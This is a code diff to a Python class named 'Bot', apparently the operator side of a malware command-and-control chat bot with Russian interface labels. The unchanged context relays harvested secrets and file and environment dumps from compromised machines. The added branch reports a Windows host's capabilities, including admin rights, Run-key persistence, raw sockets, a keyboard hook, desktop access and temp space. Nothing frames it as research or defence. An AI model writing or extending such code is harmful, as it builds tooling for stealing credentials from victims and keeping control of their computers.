@@ -294,6 +294,14 @@ class Bot:
             if sec := parsed.get("secrets"):
                 lines.append("🔑 " + "\n🔑 ".join(dict.fromkeys(sec))[:2000])
             return "\n".join(lines) or "пусто"
+        if isinstance(parsed, dict) and ("admin" in parsed or "raw_socket" in parsed):
+            ok = lambda v: "✅" if v else "❌"
+            rows = [("права админа", parsed.get("admin")), ("запись APPDATA", parsed.get("appdata_writable")),
+                    ("Run-ключ", parsed.get("run_key")), ("подпись", parsed.get("signed")),
+                    ("сырой сокет", parsed.get("raw_socket")), ("хук", parsed.get("keyhook")),
+                    ("рабочий стол", parsed.get("desktop"))]
+            return "\n".join(f"{ok(v)} {name}" for name, v in rows if v is not None) + \
+                f"\n{parsed.get('temp_free_mb', '?')} МБ в TEMP\n{html.escape(str(parsed.get('state', '')))}"
         if isinstance(parsed, dict) and "files" in parsed and "env" in parsed:
             lines = []
             for path, vals in (parsed.get("files") or {}).items():
